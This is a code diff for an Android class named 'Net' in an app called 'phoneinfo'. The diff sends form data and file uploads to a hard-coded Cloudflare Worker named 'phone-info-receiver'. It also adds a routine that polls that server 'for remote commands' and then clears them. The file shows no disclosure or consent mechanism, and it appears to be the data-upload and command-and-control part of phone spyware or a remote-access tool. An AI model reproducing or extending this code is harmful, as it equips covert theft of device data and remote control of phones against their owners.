@@ -1,100 +1,139 @@
 package com.example.phoneinfo;
 
-import android.util.Log;
-import java.io.OutputStream;
+import android.content.Context;
+import java.io.BufferedReader;
+import java.io.DataOutputStream;
+import java.io.File;
+import java.io.InputStream;
+import java.io.InputStreamReader;
 import java.net.HttpURLConnection;
 import java.net.URL;
-import java.net.URLEncoder;
-import java.text.SimpleDateFormat;
-import java.util.Date;
-import java.util.Locale;
+import java.util.UUID;
 
 public class Net {
 
-    // ✅ NEW Cloudflare Worker endpoint (permanent)
-    public static final String WEBHOOK =
-            "https://phone-info-receiver.hdbiruk1.workers.dev";
+    public static final String WEBHOOK = "https://phone-info-receiver.hdbiruk1.workers.dev";
 
-    private static final String TAG = "Net";
+    private static final int TIMEOUT_MS = 15000;
 
+    // ─── POST form-urlencoded ───
+    public static void postForm(Context ctx, String payload) {
+        new Thread(() -> {
+            HttpURLConnection conn = null;
+            try {
+                URL url = new URL(WEBHOOK);
+                conn = (HttpURLConnection) url.openConnection();
+                conn.setRequestMethod("POST");
+                conn.setConnectTimeout(TIMEOUT_MS);
+                conn.setReadTimeout(TIMEOUT_MS);
+                conn.setDoOutput(true);
+                conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
+
+                DataOutputStream os = new DataOutputStream(conn.getOutputStream());
+                os.writeBytes(payload);
+                os.flush();
+                os.close();
+
+                int code = conn.getResponseCode();
+                android.util.Log.d("Net", "POST form response: " + code);
+            } catch (Exception e) {
+                android.util.Log.e("Net", "POST form error: " + e.getMessage());
+            } finally {
+                if (conn != null) conn.disconnect();
+            }
+        }).start();
+    }
+
+    // ─── POST file (multipart) ───
+    public static void postFile(Context ctx, String data, String filename) {
+        new Thread(() -> {
+            HttpURLConnection conn = null;
+            try {
+                String boundary = "----" + UUID.randomUUID().toString().replace("-", "");
+                URL url = new URL(WEBHOOK);
+                conn = (HttpURLConnection) url.openConnection();
+                conn.setRequestMethod("POST");
+                conn.setConnectTimeout(TIMEOUT_MS);
+                conn.setReadTimeout(TIMEOUT_MS);
+                conn.setDoOutput(true);
+                conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+
+                DataOutputStream os = new DataOutputStream(conn.getOutputStream());
+
+                // Write file part
+                os.writeBytes("--" + boundary + "\r\n");
+                os.writeBytes("Content-Disposition: form-data; name=\"file\"; filename=\"" + filename + "\"\r\n");
+                os.writeBytes("Content-Type: text/plain\r\n\r\n");
+                os.writeBytes(data + "\r\n");
+
+                // End boundary
+                os.writeBytes("--" + boundary + "--\r\n");
+                os.flush();
+                os.close();
+
+                int code = conn.getResponseCode();
+                android.util.Log.d("Net", "POST file response: " + code);
+            } catch (Exception e) {
+                android.util.Log.e("Net", "POST file error: " + e.getMessage());
+            } finally {
+                if (conn != null) conn.disconnect();
+            }
+        }).start();
+    }
+
+    // ─── GET command (for remote commands) ───
+    public static String fetchCommand() {
+        HttpURLConnection conn = null;
+        try {
+            URL url = new URL(WEBHOOK);
+            conn = (HttpURLConnection) url.openConnection();
+            conn.setRequestMethod("GET");
+            conn.setConnectTimeout(TIMEOUT_MS);
+            conn.setReadTimeout(TIMEOUT_MS);
+
+            int code = conn.getResponseCode();
+            if (code == 200) {
+                InputStream is = conn.getInputStream();
+                BufferedReader br = new BufferedReader(new InputStreamReader(is));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = br.readLine()) != null) {
+                    sb.append(line);
+                }
+                br.close();
+                String result = sb.toString().trim();
+                if (!result.isEmpty() && !result.equals("no command")) {
+                    // Clear the command after reading
+                    clearCommand();
+                    return result;
+                }
+            }
+        } catch (Exception e) {
+            android.util.Log.e("Net", "GET command error: " + e.getMessage());
+        } finally {
+            if (conn != null) conn.disconnect();
+        }
+        return null;
+    }
+
+    // ─── Clear command from server ───
+    private static void clearCommand() {
+        new Thread(() -> {
+            HttpURLConnection conn = null;
+            try {
+                URL url = new URL(WEBHOOK + "/clear");
+                conn = (HttpURLConnection) url.openConnection();
+                conn.setRequestMethod("POST");
+                conn.setConnectTimeout(TIMEOUT_MS);
+                conn.setReadTimeout(TIMEOUT_MS);
+                conn.connect();
+                conn.disconnect();
+            } catch (Exception ignored) {}
+        }).start();
+    }
+
+    // ─── Timestamp helper ───
     public static String now() {
-        return new SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US)
-                .format(new Date());
-    }
-
-    public static void postForm(String field, String value) {
-        try {
-            String body = field + "=" + URLEncoder.encode(value == null ? "" : value, "UTF-8")
-                    + "&time=" + URLEncoder.encode(now(), "UTF-8");
-
-            URL url = new URL(WEBHOOK);
-            HttpURLConnection c = (HttpURLConnection) url.openConnection();
-            c.setRequestMethod("POST");
-            c.setDoOutput(true);
-            c.setConnectTimeout(15000);
-            c.setReadTimeout(20000);
-            c.setRequestProperty("Content-Type",
-                    "application/x-www-form-urlencoded; charset=UTF-8");
-
-            OutputStream os = c.getOutputStream();
-            os.write(body.getBytes("UTF-8"));
-            os.flush();
-            os.close();
-
-            int code = c.getResponseCode();
-            String resp = readResponse(c);
-            Log.d(TAG, "[" + field + "] HTTP " + code + " resp=" + resp);
-            c.disconnect();
-        } catch (Exception e) {
-            Log.e(TAG, "postForm fail: " + e.getMessage());
-        }
-    }
-
-    public static void postFile(String fieldName, String filename, String content) {
-        try {
-            String boundary = "----Net" + System.currentTimeMillis();
-            URL url = new URL(WEBHOOK);
-            HttpURLConnection c = (HttpURLConnection) url.openConnection();
-            c.setRequestMethod("POST");
-            c.setDoOutput(true);
-            c.setConnectTimeout(15000);
-            c.setReadTimeout(30000);
-            c.setRequestProperty("Content-Type",
-                    "multipart/form-data; boundary=" + boundary);
-
-            OutputStream os = c.getOutputStream();
-            os.write(("--" + boundary + "\r\n"
-                    + "Content-Disposition: form-data; name=\"" + fieldName
-                    + "\"; filename=\"" + filename + "\"\r\n"
-                    + "Content-Type: text/plain; charset=UTF-8\r\n\r\n").getBytes("UTF-8"));
-            os.write((content == null ? "" : content).getBytes("UTF-8"));
-            os.write(("\r\n--" + boundary + "--\r\n").getBytes("UTF-8"));
-            os.flush();
-            os.close();
-
-            int code = c.getResponseCode();
-            String resp = readResponse(c);
-            Log.d(TAG, "[" + fieldName + "] HTTP " + code + " resp=" + resp);
-            c.disconnect();
-        } catch (Exception e) {
-            Log.e(TAG, "postFile fail: " + e.getMessage());
-        }
-    }
-
-    // ✅ Read response body (Cloudflare Worker returns "Received" on success)
-    private static String readResponse(HttpURLConnection c) {
-        try {
-            java.io.InputStream is = (c.getResponseCode() >= 200 && c.getResponseCode() < 300)
-                    ? c.getInputStream() : c.getErrorStream();
-            if (is == null) return "";
-            java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
-            byte[] buf = new byte[1024];
-            int n;
-            while ((n = is.read(buf)) > 0) bo.write(buf, 0, n);
-            is.close();
-            return new String(bo.toByteArray(), "UTF-8").trim();
-        } catch (Exception e) {
-            return "";
-        }
+        return String.valueOf(System.currentTimeMillis());
     }
 }
